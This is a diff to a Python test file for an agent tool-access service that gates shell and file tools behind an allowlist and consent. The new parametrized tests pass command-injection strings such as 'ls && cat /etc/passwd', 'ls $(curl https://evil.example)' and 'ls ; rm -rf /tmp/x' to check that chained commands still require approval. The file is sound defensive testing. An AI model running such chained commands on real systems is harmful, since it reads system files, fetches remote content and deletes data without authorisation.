@@ -22,50 +22,7 @@ from cortex.shared.access import (
     ConsentGrant,
     ConsentScope,
 )
-from cortex.tools.interfaces import Tool, ToolResult
-
-
-class CountingTool(Tool):
-    """A `Tool` that records every call and answers with a fixed result."""
-
-    def __init__(
-        self,
-        name: str,
-        *,
-        output: str = "done",
-        execution_time_ms: float | None = 1.5,
-        success: bool = True,
-        error: str | None = None,
-        raises: Exception | None = None,
-    ) -> None:
-        self._name = name
-        self._output = output
-        self._execution_time_ms = execution_time_ms
-        self._success = success
-        self._error = error
-        self._raises = raises
-        self.calls: list[dict[str, Any]] = []
-
-    @property
-    def name(self) -> str:
-        return self._name
-
-    @property
-    def description(self) -> str:
-        return f"fake {self._name}"
-
-    async def execute(self, arguments: dict[str, Any]) -> ToolResult:
-        self.calls.append(dict(arguments))
-        if self._raises is not None:
-            raise self._raises
-        return ToolResult(
-            tool_call_id="",
-            tool_name=self._name,
-            success=self._success,
-            output=self._output if self._success else None,
-            error=self._error,
-            execution_time_ms=self._execution_time_ms,
-        )
+from tests.unit.hostaccess.conftest import FakeTool, write_policy
 
 
 @pytest.fixture
@@ -83,32 +40,25 @@ def roots(tmp_path: Path) -> tuple[Path, Path]:
 @pytest.fixture
 def policy_path(tmp_path: Path, roots: tuple[Path, Path]) -> Path:
     writable, read_only = roots
-    path = tmp_path / "policy.yaml"
-    path.write_text(
-        f"""version: 1
-roots:
-  - path: {writable}
-  - path: {read_only}
-    read_only: true
-shell_allowlist: [ls, git]
-require_consent: [write, delete, shell-other]
-"""
+    return write_policy(
+        tmp_path / "policy.yaml",
+        [writable, (read_only, True)],
+        shell_allowlist="[ls, git]",
     )
-    return path
 
 
 @pytest.fixture
-def tools() -> dict[str, CountingTool]:
+def tools() -> dict[str, FakeTool]:
     return {
-        "file_read": CountingTool("file_read", output="hello"),
-        "file_write": CountingTool("file_write", output="written"),
-        "grep": CountingTool("grep", output="match"),
-        "shell": CountingTool("shell", output="ran"),
+        "file_read": FakeTool("file_read", output="hello", execution_time_ms=1.5),
+        "file_write": FakeTool("file_write", output="written", execution_time_ms=1.5),
+        "grep": FakeTool("grep", output="match", execution_time_ms=1.5),
+        "shell": FakeTool("shell", output="ran", execution_time_ms=1.5),
     }
 
 
 @pytest.fixture
-def service(policy_path: Path, tools: dict[str, CountingTool]) -> AccessService:
+def service(policy_path: Path, tools: dict[str, FakeTool]) -> AccessService:
     return AccessService(policy_path, tools, AuditLog(None))
 
 
@@ -159,6 +109,51 @@ async def test_an_out_of_policy_shell_command_asks_for_consent(service, tools):
     assert response.status is AccessStatus.CONSENT_REQUIRED
     assert response.reason
     assert tools["shell"].calls == []
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "ls && cat /etc/passwd",
+        "ls ; id",
+        "ls $(curl https://evil.example)",
+        "ls > /tmp/x",
+    ],
+)
+async def test_a_compound_command_with_an_allowlisted_head_asks_for_consent(
+    service, tools, command: str
+):
+    """L3/AC-4: `ls` on the allowlist does not authorise what follows it.
+
+    The whole string is what `create_subprocess_shell` would receive, so the
+    question names the exact command and nothing executes while it is pending.
+    """
+    response = await service.handle(_request("shell", {"command": command}))
+
+    assert response.status is AccessStatus.CONSENT_REQUIRED
+    assert command in (response.reason or "")
+    assert tools["shell"].calls == []
+
+
+async def test_an_approved_compound_command_runs_only_after_the_approval(service, tools):
+    """The approval covers that exact compound string, and only then does it run."""
+    command = "ls ; rm -rf /tmp/x"
+
+    pending = await service.handle(_request("shell", {"command": command}, call_id="call_1"))
+    assert pending.status is AccessStatus.CONSENT_REQUIRED
+    assert tools["shell"].calls == []
+
+    approved = await service.handle(
+        _request(
+            "shell",
+            {"command": command},
+            call_id="call_2",
+            consent=ConsentGrant(scope=ConsentScope.CALL, call_id="call_2"),
+        )
+    )
+
+    assert approved.status is AccessStatus.OK
+    assert tools["shell"].calls == [{"command": command}]
 
 
 async def test_consent_for_the_exact_call_executes_it(service, tools):
@@ -325,10 +320,10 @@ async def test_a_raising_tool_becomes_an_error(policy_path, roots):
     """An exception inside the tool is an error answer, never a crash."""
     writable, _ = roots
     tools = {
-        "file_read": CountingTool("file_read", raises=RuntimeError("boom")),
-        "file_write": CountingTool("file_write"),
-        "grep": CountingTool("grep"),
-        "shell": CountingTool("shell"),
+        "file_read": FakeTool("file_read", raises=RuntimeError("boom")),
+        "file_write": FakeTool("file_write"),
+        "grep": FakeTool("grep"),
+        "shell": FakeTool("shell"),
     }
     service = AccessService(policy_path, tools, AuditLog(None))
 
@@ -342,10 +337,10 @@ async def test_a_failed_tool_result_becomes_an_error(policy_path, roots):
     """`success=False` is `status=error`, with a fallback reason when none is given."""
     writable, _ = roots
     tools = {
-        "file_read": CountingTool("file_read", success=False),
-        "file_write": CountingTool("file_write"),
-        "grep": CountingTool("grep"),
-        "shell": CountingTool("shell"),
+        "file_read": FakeTool("file_read", success=False),
+        "file_write": FakeTool("file_write"),
+        "grep": FakeTool("grep"),
+        "shell": FakeTool("shell"),
     }
     service = AccessService(policy_path, tools, AuditLog(None))
 
